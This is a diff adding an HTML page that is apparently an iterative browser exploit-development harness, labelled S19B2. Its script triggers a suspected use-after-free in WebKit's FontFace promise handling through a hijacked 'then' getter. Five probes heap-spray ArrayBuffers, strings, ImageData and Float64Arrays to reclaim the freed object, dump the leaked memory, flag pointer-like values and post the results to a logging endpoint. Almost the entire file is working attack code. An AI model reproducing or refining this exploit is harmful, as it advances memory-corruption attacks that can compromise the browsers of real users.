@@ -1,0 +1,421 @@
+<!DOCTYPE html>
+<html>
+<head><meta charset="utf-8"><title>S19B2</title></head>
+<body style="background:#111;color:#0f0;font-family:monospace;padding:10px">
+<button id="b" onclick="go()" style="font-size:28px;padding:15px 40px;background:#f00;color:#fff;border:none">START</button>
+<div id="s" style="font-size:12px;margin-top:10px;white-space:pre;max-height:90vh;overflow-y:auto"></div>
+<script>
+function L(s){try{var x=new XMLHttpRequest();x.open("POST","/log",false);x.setRequestHeader("Content-Type","application/json");x.send('{"msg":"'+s.replace(/[\\"]/g,function(c){return '\\'+c;})+'"}');}catch(e){}}
+function S(s){var d=document.getElementById("s");d.textContent+=s+"\n";d.scrollTop=d.scrollHeight;}
+function hexbyte(b){return ("0"+b.toString(16)).slice(-2);}
+function hexqword(u8,off){if(off+8>u8.length)return "--------";var h="";for(var i=off+7;i>=off;i--)h+=hexbyte(u8[i]);return "0x"+h;}
+
+function go(){
+document.getElementById("b").style.display="none";
+L("=== S19B2: FontFace .then UAF — improved spray ===");
+S("running...");
+probeA();
+}
+
+// Key insight from S19B: getter fires, free works, but spray misses.
+// Possible reasons:
+// 1. Wrong spray size — FontFace/CSSFontFace C++ object is NOT 192 bytes
+// 2. Different allocator (bmalloc uses size classes, freed memory goes to specific bin)
+// 3. Need more spray or different timing
+//
+// Strategy: spray MANY different sizes, use Uint32Arrays (which allocate
+// backing store via fastMalloc, same allocator as DOM objects when IsoHeap disabled)
+
+// ====== PROBE A: Broad size sweep ======
+function probeA(){
+  L("--- A: broad size sweep spray ---");
+  try{
+    var face=new FontFace("SweepA","url(/test.ttf)");
+    document.fonts.add(face);
+
+    var triggered=false;
+    var allSpray={};
+
+    Object.defineProperty(FontFace.prototype,"then",{
+      get:function(){
+        if(triggered) return undefined;
+        triggered=true;
+        L("A: .then FIRED");
+
+        // Delete face
+        document.fonts.delete(face);
+        // Also try to clear fonts set
+        document.fonts.forEach(function(f){try{document.fonts.delete(f);}catch(e){}});
+        document.body.offsetHeight;
+        face=null;
+
+        // GC pressure — allocate and release to force collection
+        var trash=[];
+        for(var i=0;i<500;i++) trash.push(new ArrayBuffer(1024));
+        trash=null;
+
+        // Broad spray: 16 to 1024 bytes, step 8, 50 buffers each
+        // One of these should match the FontFace object size
+        for(var sz=16;sz<=1024;sz+=8){
+          var arr=[];
+          for(var i=0;i<50;i++){
+            var ab=new ArrayBuffer(sz);
+            var v=new Uint8Array(ab);
+            for(var j=0;j<sz;j++) v[j]=0xAA;
+            arr.push(ab);
+          }
+          allSpray[sz]=arr;
+        }
+        L("A: sprayed "+Object.keys(allSpray).length+" sizes x 50");
+        return undefined;
+      },
+      configurable:true
+    });
+
+    face.load();
+
+    setTimeout(function(){
+      delete FontFace.prototype.then;
+      L("A: triggered="+triggered);
+      if(!triggered){probeB();return;}
+
+      var totalHits=0;
+      for(var sz in allSpray){
+        var arr=allSpray[sz];
+        for(var i=0;i<arr.length;i++){
+          var u8=new Uint8Array(arr[i]);
+          var hit=false;
+          for(var j=0;j<u8.length;j++){
+            if(u8[j]!==0xAA){hit=true;break;}
+          }
+          if(hit){
+            totalHits++;
+            if(totalHits<=5){
+              L("A: *** HIT sz="+sz+" buf="+i+" ***");
+              for(var off=0;off<Math.min(parseInt(sz),128);off+=8){
+                L("  +0x"+("0"+off.toString(16)).slice(-2)+": "+hexqword(u8,off));
+              }
+            }
+          }
+        }
+      }
+      L("A: totalHits="+totalHits);
+      allSpray=null;
+      probeB();
+    },500);
+  }catch(e){L("A: err: "+e.message);delete FontFace.prototype.then;probeB();}
+}
+
+// ====== PROBE B: Spray with Strings (WTF::String, same allocator as DOM) ======
+function probeB(){
+  L("--- B: String spray ---");
+  try{
+    var face=new FontFace("StringB","url(/test.ttf)");
+    document.fonts.add(face);
+
+    var triggered=false;
+    var strSpray=[];
+
+    Object.defineProperty(FontFace.prototype,"then",{
+      get:function(){
+        if(triggered) return undefined;
+        triggered=true;
+        L("B: .then FIRED");
+
+        document.fonts.delete(face);
+        document.fonts.forEach(function(f){try{document.fonts.delete(f);}catch(e){}});
+        document.body.offsetHeight;
+        face=null;
+
+        // GC
+        for(var i=0;i<500;i++) new ArrayBuffer(2048);
+
+        // Spray strings of various lengths
+        // Strings in WebKit use StringImpl which is allocated via fastMalloc
+        // StringImpl header ~24 bytes + data
+        // Total allocation = 24 + length*2 (UTF-16) or 24 + length (8-bit)
+        for(var len=8;len<=256;len+=4){
+          for(var i=0;i<30;i++){
+            var s="";
+            for(var j=0;j<len;j++) s+=String.fromCharCode(0x4100+(i&0xFF));
+            strSpray.push(s);
+          }
+        }
+        L("B: sprayed "+strSpray.length+" strings");
+        return undefined;
+      },
+      configurable:true
+    });
+
+    face.load();
+
+    setTimeout(function(){
+      delete FontFace.prototype.then;
+      L("B: triggered="+triggered);
+      // Can't directly check string backing stores from JS
+      // But if a string spray hit, the FontFace data might be readable
+      // through some other mechanism
+      L("B: string spray done (can't inspect directly)");
+      probeC();
+    },400);
+  }catch(e){L("B: err: "+e.message);delete FontFace.prototype.then;probeC();}
+}
+
+// ====== PROBE C: Spray with canvas ImageData (large contiguous buffers) ======
+function probeC(){
+  L("--- C: Canvas ImageData spray ---");
+  try{
+    var face=new FontFace("CanvasC","url(/test.ttf)");
+    document.fonts.add(face);
+
+    var triggered=false;
+    var imgSpray=[];
+
+    Object.defineProperty(FontFace.prototype,"then",{
+      get:function(){
+        if(triggered) return undefined;
+        triggered=true;
+        L("C: .then FIRED");
+
+        document.fonts.delete(face);
+        document.body.offsetHeight;
+        face=null;
+
+        for(var i=0;i<300;i++) new ArrayBuffer(512);
+
+        // Spray ImageData objects — these have internal Uint8ClampedArray
+        // The backing ArrayBuffer is allocated via ArrayBuffer allocator
+        // but the ImageData C++ object is allocated via fastMalloc
+        var c=document.createElement("canvas");c.width=16;c.height=1;
+        var ctx=c.getContext("2d");
+        for(var i=0;i<100;i++){
+          var id=ctx.createImageData(16,1); // 64 bytes
+          for(var j=0;j<64;j++) id.data[j]=0xBB;
+          imgSpray.push(id);
+        }
+        // Also different sizes
+        for(var w=1;w<=32;w++){
+          var id2=ctx.createImageData(w,1); // w*4 bytes
+          for(var j=0;j<w*4;j++) id2.data[j]=0xBB;
+          imgSpray.push(id2);
+        }
+        L("C: sprayed "+imgSpray.length+" ImageData objects");
+        return undefined;
+      },
+      configurable:true
+    });
+
+    face.load();
+
+    setTimeout(function(){
+      delete FontFace.prototype.then;
+      L("C: triggered="+triggered);
+      if(!triggered){probeD();return;}
+
+      var hits=0;
+      for(var i=0;i<imgSpray.length;i++){
+        var d=imgSpray[i].data;
+        for(var j=0;j<d.length;j++){
+          if(d[j]!==0xBB){
+            hits++;
+            L("C: *** HIT ImageData["+i+"] w="+imgSpray[i].width+" ***");
+            var dump="";
+            for(var k=0;k<Math.min(d.length,64);k++) dump+=hexbyte(d[k]);
+            L("C: data="+dump);
+            break;
+          }
+        }
+        if(hits>=3) break;
+      }
+      L("C: hits="+hits);
+      probeD();
+    },400);
+  }catch(e){L("C: err: "+e.message);delete FontFace.prototype.then;probeD();}
+}
+
+// ====== PROBE D: Spray with Float64Array (8-byte aligned, various sizes) ======
+function probeD(){
+  L("--- D: Float64Array spray + delayed scan ---");
+  try{
+    var face=new FontFace("Float64D","url(/test.ttf)");
+    document.fonts.add(face);
+
+    var triggered=false;
+    var f64Spray=[];
+
+    Object.defineProperty(FontFace.prototype,"then",{
+      get:function(){
+        if(triggered) return undefined;
+        triggered=true;
+        L("D: .then FIRED");
+
+        document.fonts.delete(face);
+        document.body.offsetHeight;
+        face=null;
+
+        // Aggressive GC: many alloc/dealloc cycles
+        for(var round=0;round<10;round++){
+          var tmp=[];
+          for(var i=0;i<100;i++) tmp.push(new ArrayBuffer(256));
+          tmp=null;
+        }
+
+        // Spray Float64Arrays — backing store allocated via ArrayBuffer
+        // which uses fastMalloc when buffer is small
+        for(var elems=1;elems<=64;elems++){
+          for(var i=0;i<20;i++){
+            var f=new Float64Array(elems);
+            for(var j=0;j<elems;j++) f[j]=3.14;
+            f64Spray.push(f);
+          }
+        }
+        L("D: sprayed "+f64Spray.length+" Float64Arrays (1-64 elems x 20)");
+        return undefined;
+      },
+      configurable:true
+    });
+
+    face.load();
+
+    setTimeout(function(){
+      delete FontFace.prototype.then;
+      L("D: triggered="+triggered);
+      if(!triggered){probeE();return;}
+
+      var hits=0;
+      for(var i=0;i<f64Spray.length;i++){
+        var f=f64Spray[i];
+        for(var j=0;j<f.length;j++){
+          if(f[j]!==3.14){
+            hits++;
+            L("D: *** HIT Float64["+i+"] elems="+f.length+" idx="+j+" ***");
+            L("D: value="+f[j]+" hex="+hexqword(new Uint8Array(f.buffer),j*8));
+            // Dump all values
+            var dump="";
+            for(var k=0;k<Math.min(f.length,16);k++){
+              dump+=hexqword(new Uint8Array(f.buffer),k*8)+" ";
+            }
+            L("D: "+dump);
+            break;
+          }
+        }
+        if(hits>=3) break;
+      }
+      L("D: hits="+hits);
+      probeE();
+    },500);
+  }catch(e){L("D: err: "+e.message);delete FontFace.prototype.then;probeE();}
+}
+
+// ====== PROBE E: Thenable + multiple FontFace objects + delayed free ======
+function probeE(){
+  L("--- E: thenable + 10 faces + delayed destruction ---");
+  try{
+    var faces=[];
+    for(var i=0;i<10;i++){
+      var f=new FontFace("Multi"+i,"url(/test.ttf)");
+      document.fonts.add(f);
+      faces.push(f);
+    }
+    L("E: added 10 faces");
+
+    var eTriggered=false;
+    var eSpray=null;
+    var thenCallCount=0;
+
+    Object.defineProperty(FontFace.prototype,"then",{
+      get:function(){
+        thenCallCount++;
+        if(eTriggered) return undefined;
+        eTriggered=true;
+        L("E: .then getter #"+thenCallCount+" — returning thenable function");
+
+        return function(resolve,reject){
+          L("E: thenable CALLED");
+
+          // Delete ALL faces
+          for(var i=0;i<faces.length;i++){
+            try{document.fonts.delete(faces[i]);}catch(e){}
+          }
+          // Force layout
+          document.body.offsetHeight;
+          faces=[];
+
+          // Heavy GC
+          for(var r=0;r<10;r++){
+            var tmp=[];
+            for(var i=0;i<200;i++) tmp.push(new ArrayBuffer(512));
+            tmp=null;
+          }
+
+          // Spray across ALL common size classes
+          eSpray={};
+          var sizes=[32,48,64,80,96,112,128,144,160,176,192,208,224,240,256,288,320,352,384,448,512];
+          for(var si=0;si<sizes.length;si++){
+            var sz=sizes[si];
+            var arr=[];
+            for(var i=0;i<40;i++){
+              var ab=new ArrayBuffer(sz);
+              var v=new Uint8Array(ab);
+              for(var j=0;j<sz;j++) v[j]=0xEE;
+              arr.push(ab);
+            }
+            eSpray[sz]=arr;
+          }
+          L("E: freed 10 faces + sprayed "+sizes.length+"x40 buffers");
+
+          // DON'T resolve — let the promise hang
+          // The engine may still try to access the freed FontFace
+          // after our function returns
+          L("E: NOT calling resolve — leaving promise pending");
+        };
+      },
+      configurable:true
+    });
+
+    // Start loading all faces
+    for(var i=0;i<faces.length;i++) faces[i].load();
+    L("E: all 10 loads started");
+
+    setTimeout(function(){
+      delete FontFace.prototype.then;
+      L("E: thenCallCount="+thenCallCount);
+      if(!eSpray){finish();return;}
+
+      var totalHits=0;
+      for(var sz in eSpray){
+        var arr=eSpray[sz];
+        for(var i=0;i<arr.length;i++){
+          var u8=new Uint8Array(arr[i]);
+          var hit=false;
+          for(var j=0;j<u8.length;j++){
+            if(u8[j]!==0xEE){hit=true;break;}
+          }
+          if(hit){
+            totalHits++;
+            if(totalHits<=5){
+              L("E: *** HIT sz="+sz+" buf="+i+" ***");
+              for(var off=0;off<Math.min(parseInt(sz),128);off+=8){
+                var qw=hexqword(u8,off);
+                var hi=u8[off+7],hi2=u8[off+6];
+                var tag=(hi===0&&hi2>=1)?" ***PTR":"";
+                L("  +0x"+("0"+off.toString(16)).slice(-2)+": "+qw+tag);
+              }
+            }
+          }
+        }
+      }
+      L("E: totalHits="+totalHits);
+      finish();
+    },800);
+  }catch(e){L("E: err: "+e.message);delete FontFace.prototype.then;finish();}
+}
+
+function finish(){
+  S("ALL DONE");
+  L("=== S19B2 DONE ===");
+  try{var x=new XMLHttpRequest();x.open("POST","/report",false);x.setRequestHeader("Content-Type","application/json");x.send('{"type":"s19b2"}');}catch(e){}
+}
+</script>
+</body>
+</html>
